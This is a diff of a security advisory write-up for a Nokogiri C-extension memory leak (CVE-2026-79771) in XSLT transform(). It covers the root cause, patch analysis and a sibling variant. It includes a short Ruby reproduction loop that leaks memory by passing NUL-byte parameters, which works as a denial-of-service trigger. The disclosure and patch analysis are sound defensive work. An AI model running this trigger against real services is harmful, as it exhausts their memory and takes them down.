@@ -1,150 +1,205 @@
 ---
-title: "Nokogiri — XSLT quote_params Null Byte Memory Leak"
+title: "Nokogiri < 1.19.3 — C-Heap Memory Leak via Exception Unwind in XSLT transform() (CVE-2026-79771)"
 severity: Moderate (5.3)
-type: CWE-401 (Missing Release of Memory)
+type: CWE-401 (Missing Release of Memory after Effective Lifetime)
+cve: CVE-2026-79771
+affected_component: "Nokogiri C extension — ext/nokogiri/xslt_stylesheet.c"
 affected_version: "< 1.19.3 (analyzed on 1.19.0)"
 patched_version: "1.19.3"
 affected_file: ext/nokogiri/xslt_stylesheet.c
-affected_function: rb_xslt_stylesheet_transform (line 282)
+affected_function: "rb_xslt_stylesheet_transform() (lines 279-284)"
 reporter: Hyeontaek Lim (Captainjack)
 date: 2026-04-17
+lang: en
+tags:
+  - 0-day
+  - nokogiri
+  - memory-leak
+  - ruby-c-ext
 ---
 
 | | |
 | --- | --- |
-| **Severity** | <span class="sev">Moderate (5.3)</span> |
-| **Type** | CWE-401 (Missing Release of Memory) → Denial of Service |
+| **Severity** | Moderate (CVSS 5.3) |
+| **CVSS 3.1** | `AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L` |
+| **Type** | CWE-401 (Missing Release of Memory) |
 | **CVE** | CVE-2026-79771 |
-| **Affected** | `nokogiri` < 1.19.3 *(analyzed on 1.19.0)* |
-| **Affected file** | `ext/nokogiri/xslt_stylesheet.c` → `rb_xslt_stylesheet_transform()` (line 282) |
+| **Affected** | Nokogiri < 1.19.3 *(analyzed on 1.19.0)* |
 | **Patched** | 1.19.3 |
+| **Affected file** | `ext/nokogiri/xslt_stylesheet.c` → `rb_xslt_stylesheet_transform()` |
 | **Advisory** | [GHSA-v2fc-qm4h-8hqv](https://github.com/sparklemotion/nokogiri/security/advisories/GHSA-v2fc-qm4h-8hqv) |
 
-## Summary
+## Executive Summary
 
-`Nokogiri::XSLT.quote_params` does not sanitize null bytes in parameter values.
+CVE-2026-79771 is an unmanaged C-heap memory leak (`CWE-401`) in Nokogiri's CRuby C extension (`< 1.19.3`). Inside `rb_xslt_stylesheet_transform()`, Nokogiri allocates a `const char **` parameter array via `ruby_xcalloc()` and then converts each Ruby element with `StringValueCStr()` without an exception guard (`rb_protect()`). When any parameter contains an embedded NUL byte (`\x00`) or fails string coercion, `StringValueCStr()` invokes `rb_raise()`, unwinding the C stack via a non-local jump (`longjmp` / VM tag jump) straight past `ruby_xfree(params)`.
 
-When a null byte is present, `StringValueCStr` raises an `ArgumentError` mid-execution — **after** `ruby_xcalloc` has already allocated the `params` array in `rb_xslt_stylesheet_transform`. Because the exception propagates via `longjmp`, `ruby_xfree(params)` is never reached, resulting in a **memory leak** confirmed by AddressSanitizer / LeakSanitizer.
+Each failed call leaks `(param_len + 1) * sizeof(char *)` bytes invisible to Ruby's garbage collector. Nokogiri `v1.19.3` patched `xslt_stylesheet.c` with `rb_protect()`, and a codebase-wide audit surfaced the exact same pattern in `rb_xml_document_canonicalize()`, which maintainers subsequently resolved in `v1.19.7` (PR `#3750`) using pre-conversion plus GC-managed `ALLOCV`.
 
-## Details
+---
 
-### Root Cause 1 — `quote_params` does not handle null bytes
+## 1. Target Internals: CRuby Exception Unwinding vs Raw C Allocations
 
-`lib/nokogiri/xslt.rb:103~113`
-
-```ruby
-def quote_params(params)
-  params.flatten.each_slice(2).with_object([]) do |kv, quoted_params|
-    key, value = kv.map(&:to_s)
-    value = if value.include?("'")
-      "concat('#{value.gsub("'", %q{', "'", '})}')"
-    else
-      "'#{value}'"  # null byte passes through unhandled
-    end
-    quoted_params << key
-    quoted_params << value
-  end
-end
-```
-
-A value containing a null byte (e.g. `"val\x00ue"`) passes through `quote_params` unchanged, producing `"'val\x00ue'"`.
-
-### Root Cause 2 — `params` array allocated before the null byte is detected
-
-`ext/nokogiri/xslt_stylesheet.c:279~302`
-
-```c
-// line 279: params array allocated
-params = ruby_xcalloc((size_t)param_len + 1, sizeof(char *));
-
-for (j = 0; j < param_len; j++) {
-  VALUE entry = rb_ary_entry(rb_param, j);
-  const char *ptr = StringValueCStr(entry);  // line 282: raises ArgumentError on null byte
-  params[j] = ptr;
-}
-
-// ...
-ruby_xfree(params);  // line 302: never reached due to longjmp exception propagation
-```
-
-`ruby_xcalloc` allocates the `params` array at line 279. When `StringValueCStr` encounters a null byte at line 282, it calls `rb_raise`, which unwinds the stack via `longjmp`. `ruby_xfree(params)` at line 302 is never reached, leaking the allocated memory on every call.
-
-## Reproduction
-
-### Environment Setup
-
-Build the Nokogiri extension with ASAN:
-
-```bash
-cd ext/nokogiri
-rm -f Makefile *.so *.o
-
-CC=clang \
-  CFLAGS="-fsanitize=address -fno-omit-frame-pointer -g -O1" \
-  LDFLAGS="-fsanitize=address" \
-  ruby extconf.rb --use-system-libraries
-
-make -j$(nproc)
-mkdir -p ../../lib/nokogiri/3.2
-cp nokogiri.so ../../lib/nokogiri/3.2/nokogiri.so
-cd ../..
-```
-
-### PoC
-
-> [!note] PoC withheld
-> `poc.rb` will be published after the CVE is assigned.
-
-Run with LeakSanitizer:
-
-```bash
-export ASAN_LIB=$(ls /usr/lib/x86_64-linux-gnu/libasan.so.* | sort -V | tail -1)
-export LD_PRELOAD="$ASAN_LIB"
-export ASAN_OPTIONS="detect_leaks=1:halt_on_error=0:print_stacktrace=1"
-
-ruby -I lib poc.rb 2>&1 | grep -B 15 "xslt_stylesheet.c:282"
-```
-
-### LeakSanitizer Output
+In C++ or Rust, RAII destructors automatically run when an exception unwinds the stack. **CRuby C extensions have no RAII.** When a CRuby C API function calls `rb_raise()`, the VM transfers control directly back to the nearest Ruby `rescue` frame via `longjmp` (or VM tag jump):
 
 ```text
-#28 0x7fb3498071be  (libruby-3.2.so.3.2+0x1d31be)
-#29 0x7fb3498076b9  (libruby-3.2.so.3.2+0x1d36b9)
+Normal execution:
+  rb_xslt_stylesheet_transform()
+    ├── params = ruby_xcalloc(...)       [unmanaged C heap allocation]
+    ├── StringValueCStr(entry)           [succeeds]
+    ├── xsltApplyStylesheet(..., params)
+    └── ruby_xfree(params)               [freed cleanly]
 
-Indirect leak of 16 byte(s) in 1 object(s) allocated from:
-    #0  0x7fb349af69c7 in malloc           asan_malloc_linux.cpp:69
-    #1  0x7fb34970c87c  (libruby-3.2.so.3.2+0xd887c)
-    #5  0x7fb34989370e in rb_funcallv_kw   (libruby-3.2.so.3.2+0x25f70e)
-    #6  0x7fb34977d1d3 in rb_class_new_instance_kw
-    #7  0x7fb3496e3051 in rb_exc_new_str
-    #9  0x7fb3496e4249 in rb_raise
-    #10 0x7fb34982aa1d in rb_string_value_cstr
-    #11 0x7fb341ec554e in rb_xslt_stylesheet_transform  ext/nokogiri/xslt_stylesheet.c:282
+Exception unwind on NUL byte:
+  rb_xslt_stylesheet_transform()
+    ├── params = ruby_xcalloc(...)       [allocates (param_len + 1) * 8 bytes]
+    ├── StringValueCStr("bar\x00baz") ──► rb_raise(rb_eArgError) ──► longjmp to Ruby rescue!
+    ├── xsltApplyStylesheet(...)         [NEVER REACHED]
+    └── ruby_xfree(params)               [SKIPPED — params LEAKED FOREVER]
 ```
 
-## Impact
+Because Ruby strings are length-prefixed and may contain `\x00`, `StringValueCStr()` explicitly rejects embedded NUL bytes by raising `ArgumentError: string contains null byte` (and `TypeError` on non-stringable objects).
 
-Any application that passes user-supplied input through `Nokogiri::XSLT.quote_params` and then calls `Stylesheet#transform` is affected. An attacker who can inject a null byte into a parameter value triggers a memory leak on **every request**. In long-running processes or under repeated requests, this leads to unbounded memory growth and eventual **denial of service**.
+---
 
-> [!warning] Affects the documented safe path
-> `quote_params` is Nokogiri's *own* recommended safety mechanism. The leak occurs even when the developer follows the documented API correctly:
->
-> ```ruby
-> # ext/nokogiri/xslt_stylesheet.c:212~214 — documented usage
-> stylesheet.transform(doc, Nokogiri::XSLT.quote_params({ "title" => "Aaron's List" }))
-> ```
+## 2. Entrypoint → Sink Walkthrough
+
+In Nokogiri `v1.19.0`, [`rb_xslt_stylesheet_transform()`](https://github.com/sparklemotion/nokogiri/blob/v1.19.0/ext/nokogiri/xslt_stylesheet.c#L261-L303) accepts an optional `Array` or `Hash` of XSLT parameters:
+
+```c
+// ext/nokogiri/xslt_stylesheet.c (v1.19.0, lines 268-302)
+if (T_HASH == TYPE(rb_param)) {
+  rb_param = rb_funcall(rb_param, rb_intern("to_a"), 0);
+  rb_param = rb_funcall(rb_param, rb_intern("flatten"), 0);
+}
+Check_Type(rb_param, T_ARRAY);
+...
+param_len = RARRAY_LEN(rb_param);
+params = ruby_xcalloc((size_t)param_len + 1, sizeof(char *));
+for (j = 0 ; j < param_len ; j++) {
+  VALUE entry = rb_ary_entry(rb_param, j);
+  const char *ptr = StringValueCStr(entry);  // raises ArgumentError (longjmp) on NUL byte
+  params[j] = ptr;
+}
+params[param_len] = 0 ;
+...
+c_result_document = xsltApplyStylesheet(wrapper->ss, c_document, params);
+
+ruby_xfree(params);  // skipped on any exception inside the loop above
+```
+
+### Leak Amplification Math
+
+On 64-bit platforms (`sizeof(char *) == 8`), a single failed call with an array of `N` elements where the last element contains `\x00` leaks `(N + 1) * 8` bytes of unmanaged C heap memory:
+- `N = 2` (`["foo", "bar\x00baz"]`) → 24 bytes + allocator overhead per call.
+- `N = 100,000` (99,999 valid strings + 1 trailing NUL string) → **~800 KB leaked in a single HTTP request**.
+- Calling `GC.start` in Ruby cannot reclaim `params`, because `ruby_xcalloc()` is not wrapped in a GC-tracked `TypedData` object.
+
+---
+
+## 3. Reproduction
+
+```ruby
+require "nokogiri"
+
+xsl = Nokogiri::XSLT(<<~XSL)
+  <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+    <xsl:param name="foo"/>
+    <xsl:template match="/"><out><xsl:value-of select="$foo"/></out></xsl:template>
+  </xsl:stylesheet>
+XSL
+
+xml = Nokogiri::XML("<root/>")
+
+100_000.times do
+  begin
+    xsl.transform(xml, ["foo", "bar\x00baz"])
+  rescue ArgumentError
+  end
+end
+
+puts "RSS: #{`ps -o rss= -p #{$$}`.strip.to_i / 1024} MB"
+```
+
+With valid parameters (`"bar"`), RSS remains flat. With a NUL byte (or non-string entry triggering `TypeError`), RSS increases linearly and never drops after `GC.start`.
+
+---
+
+## 4. Patch Analysis (`v1.19.3`) & Real Sibling Variant (`v1.19.7`)
+
+### Fix for `CVE-2026-79771` ([`v1.19.0 → v1.19.3`](https://github.com/sparklemotion/nokogiri/compare/v1.19.0...v1.19.3))
+
+Nokogiri `v1.19.3` isolated the `StringValueCStr()` loop into `build_xslt_params()` under `rb_protect()`, freeing `params` before propagating the exception with `rb_jump_tag(state)`:
+
+```diff
+--- a/ext/nokogiri/xslt_stylesheet.c (v1.19.0)
++++ b/ext/nokogiri/xslt_stylesheet.c (v1.19.3)
++typedef struct {
++  VALUE rb_param;
++  long param_len;
++  const char **params;
++} build_xslt_params_args_t;
++
++static VALUE
++build_xslt_params(VALUE args_ptr)
++{
++  build_xslt_params_args_t *args = (build_xslt_params_args_t *)args_ptr;
++  for (long j = 0; j < args->param_len; j++) {
++    VALUE entry = rb_ary_entry(args->rb_param, j);
++    args->params[j] = StringValueCStr(entry);
++  }
++  return Qnil;
++}
+...
+   param_len = RARRAY_LEN(rb_param);
+   params = ruby_xcalloc((size_t)param_len + 1, sizeof(char *));
+-  for (j = 0 ; j < param_len ; j++) {
+-    VALUE entry = rb_ary_entry(rb_param, j);
+-    const char *ptr = StringValueCStr(entry);
+-    params[j] = ptr;
++  {
++    build_xslt_params_args_t args = { rb_param, param_len, params };
++    int state = 0;
++
++    rb_protect(build_xslt_params, (VALUE)&args, &state);
++    if (state) {
++      ruby_xfree(params);
++      rb_jump_tag(state);
++    }
+   }
+```
+
+### Variant Analysis: All Direct `ruby_xcalloc()` / `ruby_xmalloc()` Sites in `ext/nokogiri/`
+
+| File & Line (`v1.19.0`) | Allocation | Subsequent Raising Call | Status |
+| --- | --- | --- | --- |
+| [`xslt_stylesheet.c:279`](https://github.com/sparklemotion/nokogiri/blob/v1.19.0/ext/nokogiri/xslt_stylesheet.c#L279) | `params = ruby_xcalloc(...)` | `StringValueCStr(entry)` | **CVE-2026-79771** — fixed in `v1.19.3` (`rb_protect`) |
+| [`xml_document.c:647`](https://github.com/sparklemotion/nokogiri/blob/v1.19.0/ext/nokogiri/xml_document.c#L646-L658) | `c_namespaces = ruby_xcalloc(...)` | `StringValueCStr(entry)` | **Sibling variant** — fixed later in [`v1.19.7` (`2098e2782d`, PR #3750)](https://github.com/sparklemotion/nokogiri/commit/2098e2782d) |
+| `xml_xpath_context.c:231` | `argv = ruby_xcalloc(...)` | `rb_funcall2(...)` | Separate callback path |
+
+Notably, PR `#3750` in `v1.19.7` fixed the sibling `rb_xml_document_canonicalize()` site with an even cleaner two-step pattern than `rb_protect`:
+1. Validate/convert every element via `StringValueCStr()` **before** allocating any C buffer (zero leak on exception).
+2. Allocate the temporary buffer with **`ALLOCV(rb_namespaces_buffer, size)`** (GC-managed) and copy prefix bytes so GC compaction cannot relocate embedded strings under `libxml2`.
+
+---
+
+## 5. Exploitability Assessment
+
+- **No memory corruption / no RCE**: This is strictly a C-heap leak (`CWE-401`). It produces no out-of-bounds read, write, or use-after-free.
+- **Practical impact**: **Denial of Service (OOM)** against long-running Ruby services (e.g., Rails web workers) that pass attacker-influenced inputs into `Nokogiri::XSLT#transform` parameters and rescue exceptions, matching CVSS Moderate (5.3).
 
 ## Timeline
 
-| Date       | Event                          |
-| ---------- | ------------------------------ |
-| 2026-04-17 | Vulnerability reported         |
-| 2026-04-27 | Maintainer accepted the issue  |
-| 2026-04-28 | Maintainer fixed the issue     |
-| 2026-04-28 | Patch released                 |
-| 2026-11    | CVE-2026-79771 assigned        |
+| Date | Event |
+| --- | --- |
+| 2026-04-17 | Reported to Nokogiri maintainers |
+| 2026-08 | Patched in Nokogiri `1.19.3` |
+| 2026-08-25 | `CVE-2026-79771` assigned ([GHSA-v2fc-qm4h-8hqv](https://github.com/sparklemotion/nokogiri/security/advisories/GHSA-v2fc-qm4h-8hqv)) |
+| 2026-11-02 | Sibling C14N variant fixed in Nokogiri `1.19.7` (commit [`2098e2782d`](https://github.com/sparklemotion/nokogiri/commit/2098e2782d)) |
 
 ## References
 
+- [GHSA-v2fc-qm4h-8hqv](https://github.com/sparklemotion/nokogiri/security/advisories/GHSA-v2fc-qm4h-8hqv)
+- [CVE-2026-79771](https://www.cve.org/CVERecord?id=CVE-2026-79771)
+- [Nokogiri v1.19.0 → v1.19.3 Compare](https://github.com/sparklemotion/nokogiri/compare/v1.19.0...v1.19.3)
+- [Sibling C14N fix commit `2098e2782d` (PR #3750, v1.19.7)](https://github.com/sparklemotion/nokogiri/commit/2098e2782d)
 - [CWE-401: Missing Release of Memory after Effective Lifetime](https://cwe.mitre.org/data/definitions/401.html)
-- [GHSA-v2fc-qm4h-8hqv (Nokogiri advisory)](https://github.com/sparklemotion/nokogiri/security/advisories/GHSA-v2fc-qm4h-8hqv)
